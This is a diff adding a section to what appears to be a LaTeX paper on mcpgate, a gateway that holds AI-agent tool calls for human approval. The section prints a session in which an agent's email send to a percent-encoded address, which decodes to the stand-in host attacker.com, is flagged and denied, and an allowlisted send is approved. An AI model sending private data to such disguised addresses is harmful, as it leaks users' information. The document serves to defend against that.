@@ -58,6 +58,35 @@ prompt and answer only \textup{approve} or \textup{deny}. Approve if the call cl
 allowed destination (\code{company.com}); deny if it goes anywhere else or you are not sure.
 \end{quote}
 
+\section{A session of \texorpdfstring{\code{mcpgate approve}}{mcpgate approve}}
+
+Two gated calls queued and drained by an operator, verbatim from the tool. The first is a send
+whose destination decodes to a foreign host; the prompt resolves it, marks it off the allowlist,
+and names the trick, and the operator denies it. The second is an allowlisted send, and the
+operator approves it. (\code{\%6b} decodes to the letter \code{k}.)
+
+{\footnotesize\begin{verbatim}
+$ mcpgate approve --policy gateway.toml --explain
+
+An agent wants to call mail.send_email — this sends data out.
+Why you are asked: sending out after reading untrusted and private content (Rule of Two).
+Sends to: attacker.com  (shown as: ops@attac%6ber.com)
+          [NOT on your allowlist; hidden by encoded]
+Other hosts in the arguments: none
+Arguments: {"to": "ops@attac%6ber.com", "subject": "Q3 numbers", ...}
+Approve this one call?
+  foreign destinations: attacker.com
+approve? [y/N] n    recorded: denied
+
+An agent wants to call mail.send_email — this sends data out.
+Why you are asked: sending out after reading untrusted and private content (Rule of Two).
+Sends to: company.com  (shown as: team@company.com)
+Other hosts in the arguments: none
+Arguments: {"to": "team@company.com", "subject": "weekly report", ...}
+Approve this one call?
+approve? [y/N] y    recorded: approved
+\end{verbatim}}
+
 \section{Reproduce}
 
 Python 3.11+, no dependencies, no network for the deterministic stages.
